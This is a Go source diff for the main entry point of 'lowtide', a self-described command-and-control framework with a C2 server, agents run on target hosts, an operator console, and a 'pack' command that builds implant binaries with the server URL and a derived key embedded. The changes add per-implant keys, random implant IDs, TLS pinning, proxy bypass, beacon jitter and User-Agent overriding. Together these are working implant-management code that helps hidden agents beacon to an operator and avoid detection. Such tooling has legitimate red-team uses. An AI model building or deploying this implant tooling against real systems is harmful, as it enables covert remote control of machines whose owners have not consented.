@@ -5,11 +5,14 @@
 package main
 
 import (
+	"crypto/rand"
+	"encoding/hex"
 	"flag"
 	"fmt"
 	"os"
 	"os/exec"
 	"runtime"
+	"strings"
 	"time"
 
 	"github.com/mrofcodyx/lowtide/internal/agent"
@@ -19,11 +22,13 @@ import (
 )
 
 // version can be overridden with -ldflags "-X main.version=...".
-var version = "0.1.0"
+var version = "0.2.0"
 
-// Embedded when the binary is produced by `lowtide pack`.
+// Embedded when the binary is produced by `lowtide pack`. A packed binary
+// carries the agent id and its derived agent key — never the master key.
 var (
 	embedServer = ""
+	embedID     = ""
 	embedKey    = ""
 )
 
@@ -40,7 +45,7 @@ usage: lowtide <command> [flags]
   server   start the C2 server (agent beacon endpoint + operator API)
   agent    run an agent on this host
   op       open the operator console
-  pack     build an agent binary with server URL and key embedded
+  pack     build an agent binary with server URL and a derived agent key embedded
   version  print version
 
 run "lowtide <command> -h" for command flags.
@@ -122,37 +127,72 @@ func cmdServer(args []string) int {
 	return 0
 }
 
+func readKeyLine(path string) (proto.Key, error) {
+	b, err := os.ReadFile(path)
+	if err != nil {
+		return proto.Key{}, err
+	}
+	for _, line := range strings.Split(string(b), "\n") {
+		line = strings.TrimSpace(line)
+		if line == "" || strings.HasPrefix(line, "#") {
+			continue
+		}
+		return proto.ParseKey(line)
+	}
+	return proto.Key{}, fmt.Errorf("empty key file %s", path)
+}
+
 func cmdAgent(args []string) int {
 	fs := flag.NewFlagSet("agent", flag.ExitOnError)
 	srv := fs.String("server", embedServer, "server base URL, e.g. http://10.0.0.5:8433")
-	keyFile := fs.String("key", "", "master key file")
-	keyHex := fs.String("key-hex", embedKey, "master key as hex (or use embedded)")
-	id := fs.String("id", "", "agent id (default: hostname-rand4)")
+	id := fs.String("id", embedID, "agent id (default: from --id, embedded, or hostname-rand4)")
+	keyFile := fs.String("key", "", "master key file (derives this agent's key from the id)")
+	keyHex := fs.String("key-hex", "", "master key as hex (derives this agent's key)")
+	agentKeyHex := fs.String("agent-key", embedKey, "derived agent key as hex (set in packed binaries)")
+	agentKeyFile := fs.String("agent-key-file", "", "file holding the derived agent key")
 	wait := fs.Duration("wait", 20*time.Second, "long-poll hold time per beacon")
 	jitter := fs.Float64("jitter", 0.25, "random pause fraction applied between cycles (0..1)")
 	quiet := fs.Bool("quiet", false, "no log output")
 	insecure := fs.Bool("insecure", false, "skip TLS verification")
+	tlsFP := fs.String("tls-fingerprint", "", "pin the server TLS certificate by hex sha256 fingerprint")
+	noProxy := fs.Bool("no-proxy", false, "ignore HTTP(S)_PROXY environment")
+	ua := fs.String("ua", "", "User-Agent header override")
 	fs.Parse(args)
 	if *srv == "" {
 		fmt.Fprintln(os.Stderr, "agent: --server is required (or build with `lowtide pack`)")
 		return 2
 	}
-	var key proto.Key
+	if *id == "" {
+		*id = agent.RandomID()
+	}
+	var ak proto.Key
 	var err error
-	if *keyFile != "" {
-		key, err = proto.LoadKeyFile(*keyFile)
-	} else if *keyHex != "" {
-		key, err = proto.ParseKey(*keyHex)
-	} else {
-		err = fmt.Errorf("no key: pass --key, --key-hex, or build with `lowtide pack`")
+	switch {
+	case *agentKeyFile != "":
+		ak, err = readKeyLine(*agentKeyFile)
+	case *agentKeyHex != "":
+		ak, err = proto.ParseKey(*agentKeyHex)
+	case *keyFile != "" || *keyHex != "":
+		var master proto.Key
+		if *keyFile != "" {
+			master, err = proto.LoadKeyFile(*keyFile)
+		} else {
+			master, err = proto.ParseKey(*keyHex)
+		}
+		if err == nil {
+			ak = master.AgentKey(*id)
+		}
+	default:
+		err = fmt.Errorf("no key: pass --key (master, derives the per-agent key), --agent-key, or build with `lowtide pack`")
 	}
 	if err != nil {
 		fmt.Fprintln(os.Stderr, "agent:", err)
 		return 1
 	}
 	a, err := agent.New(agent.Config{
-		Server: *srv, Key: key, ID: *id, Wait: *wait, Jitter: *jitter,
-		Quiet: *quiet, Insecure: *insecure,
+		Server: *srv, Key: ak, ID: *id, Wait: *wait, Jitter: *jitter,
+		Quiet: *quiet, Insecure: *insecure, TLSFingerprint: *tlsFP,
+		NoProxy: *noProxy, UserAgent: *ua,
 	})
 	if err != nil {
 		fmt.Fprintln(os.Stderr, "agent:", err)
@@ -171,13 +211,18 @@ func cmdOp(args []string) int {
 	keyFile := fs.String("key", "lowtide.key", "master key file")
 	token := fs.String("token", os.Getenv("LOWTIDE_TOKEN"), "operator bearer token")
 	insecure := fs.Bool("insecure", false, "skip TLS verification")
+	tlsFP := fs.String("tls-fingerprint", "", "pin the server TLS certificate by hex sha256 fingerprint")
+	noProxy := fs.Bool("no-proxy", false, "ignore HTTP(S)_PROXY environment")
 	fs.Parse(args)
 	key, err := proto.LoadKeyFile(*keyFile)
 	if err != nil {
 		fmt.Fprintln(os.Stderr, "op:", err)
 		return 1
 	}
-	client := op.New(op.Config{Server: *srv, Key: key, Token: *token, Insecure: *insecure})
+	client := op.New(op.Config{
+		Server: *srv, Key: key, Token: *token, Insecure: *insecure,
+		TLSFingerprint: *tlsFP, NoProxy: *noProxy,
+	})
 	return op.REPL(client)
 }
 
@@ -185,24 +230,31 @@ func cmdPack(args []string) int {
 	fs := flag.NewFlagSet("pack", flag.ExitOnError)
 	out := fs.String("o", "agent.bin", "output binary")
 	srv := fs.String("server", "", "server URL to embed")
-	keyFile := fs.String("key", "lowtide.key", "master key file to embed")
+	keyFile := fs.String("key", "lowtide.key", "master key file (not embedded; used to derive the agent key)")
+	id := fs.String("id", "", "agent id for this implant (default: ag-<8 hex>)")
 	fs.Parse(args)
 	if *srv == "" {
 		fmt.Fprintln(os.Stderr, "pack: --server is required")
 		return 2
 	}
-	key, err := proto.LoadKeyFile(*keyFile)
+	master, err := proto.LoadKeyFile(*keyFile)
 	if err != nil {
 		fmt.Fprintln(os.Stderr, "pack:", err)
 		return 1
 	}
-	ld := fmt.Sprintf("-s -w -X main.embedServer=%s -X main.embedKey=%s", *srv, key.String())
-	cmd := exec.Command("go", "build", "-trimpath", "-ldflags", ld, "-o", *out, ".")
+	if *id == "" {
+		b := make([]byte, 4)
+		rand.Read(b)
+		*id = "ag-" + hex.EncodeToString(b)
+	}
+	ak := master.AgentKey(*id)
+	ld := fmt.Sprintf("-s -w -X main.embedServer=%s -X main.embedID=%s -X main.embedKey=%s", *srv, *id, ak.String())
+	cmd := exec.Command("go", "build", "-buildvcs=false", "-trimpath", "-ldflags", ld, "-o", *out, ".")
 	cmd.Stdout, cmd.Stderr = os.Stdout, os.Stderr
 	if err := cmd.Run(); err != nil {
 		fmt.Fprintln(os.Stderr, "pack:", err)
 		return 1
 	}
-	fmt.Printf("wrote %s (server %s, key embedded)\n", *out, *srv)
+	fmt.Printf("wrote %s (server %s, agent id %s, derived key embedded; master key not embedded)\n", *out, *srv, *id)
 	return 0
 }
